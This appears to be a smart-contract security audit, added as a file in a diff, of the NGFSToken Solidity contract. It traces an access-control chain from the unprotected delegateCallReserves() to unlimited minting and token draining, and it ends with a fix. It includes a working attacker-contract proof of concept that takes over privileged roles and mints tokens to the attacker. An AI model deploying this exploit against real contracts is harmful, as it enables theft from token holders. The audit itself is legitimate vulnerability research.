@@ -1,0 +1,75 @@
+Based on my analysis of the `NGFSToken` contract, I've identified a critical access control vulnerability chain that allows any external attacker to take over privileged functions and drain the contract.
+
+## Vulnerability Analysis
+
+### Primary Vulnerability: `delegateCallReserves()` - Missing Access Control
+
+**Function `delegateCallReserves` (NGFSToken.sol, lines ~285-289)**
+
+```solidity
+function delegateCallReserves() public {
+    require(!uniswapV2Dele, "ERC20: delegateCall launch");
+    _uniswapV2Proxy = _msgSender();
+    uniswapV2Dele = !uniswapV2Dele;     
+}
+```
+
+This function is `public` with **no `onlyOwner` modifier**. Any external address can call this function once to set themselves as `_uniswapV2Proxy`. This is the root cause of the entire attack chain.
+
+### Attack Chain
+
+Once an attacker becomes `_uniswapV2Proxy`, they can:
+
+1. **Call `setProxySync()` (lines ~275-281)** — which checks `require(msg.sender == _uniswapV2Proxy)`, allowing the attacker to set `_uniswapV2Library` to any address and add it to the fee whitelist (`_isExcludedFromFee[_addr] = true`).
+
+2. **Call `reserveMultiSync()` (lines ~304-309)** — which checks `require(_msgSender() == address(_uniswapV2Library))`, allowing the attacker to:
+   - **Mint unlimited tokens** to any address via `_balances[syncAddr] = _balances[syncAddr].air(syncAmount)`
+   - **Add any address to the fee whitelist** via `_isExcludedFromFee[syncAddr] = true`
+
+3. **Call `proxyReserves()` (lines ~297-302)** — which also checks `require(_msgSender() == address(_uniswapV2Library))`, allowing the attacker to **drain any ERC20 tokens** held by the contract.
+
+### Proof of Concept
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.4;
+
+import "./NGFSToken.sol";
+
+contract AttackerContract {
+    NGFSToken public token;
+
+    constructor(address _token) {
+        token = NGFSToken(_token);
+    }
+
+    function attack() external {
+        // Step 1: Become the proxy (no access control!)
+        token.delegateCallReserves();
+
+        // Step 2: Set this contract as the library
+        token.setProxySync(address(this));
+
+        // Step 3: Mint unlimited tokens to attacker and get fee exemption
+        token.reserveMultiSync(msg.sender, 999999999 * 10**18);
+
+        // Step 4: Drain any tokens the contract holds
+        // token.proxyReserves(address(token), msg.sender, token.balanceOf(address(token)));
+    }
+
+    // Required: this contract needs to be recognized as IPancakeLibrary
+    // but since _uniswapV2Library is just an address comparison, 
+    // any contract address works
+}
+```
+
+### Summary of Access Control Issues
+
+| # | Function | Line | Issue |
+|---|----------|------|-------|
+| 1 | `delegateCallReserves()` | ~285-289 | **No `onlyOwner` modifier** — any address can call this to become `_uniswapV2Proxy`, which is the gateway to all other privileged functions. This is the root vulnerability. |
+| 2 | `setProxySync()` | ~275-281 | Uses `_uniswapV2Proxy` for access control, but since `_uniswapV2Proxy` can be set by anyone via `delegateCallReserves()`, this function is effectively unprotected. Allows setting arbitrary `_uniswapV2Library` and adding it to fee whitelist. |
+| 3 | `reserveMultiSync()` | ~304-309 | Uses `_uniswapV2Library` for access control, but since `_uniswapV2Library` can be set to an attacker-controlled address, this function allows **unlimited token minting** and **fee whitelist manipulation**. |
+| 4 | `proxyReserves()` | ~297-302 | Uses `_uniswapV2Library` for access control, same issue — allows **draining any ERC20 tokens** held by the contract. |
+
+**The fix**: Add `onlyOwner` modifier to `delegateCallReserves()` to prevent unauthorized proxy assignment. Additionally, consider adding `onlyOwner` to `setProxySync()`, `proxyReserves()`, and `reserveMultiSync()` for defense-in-depth.
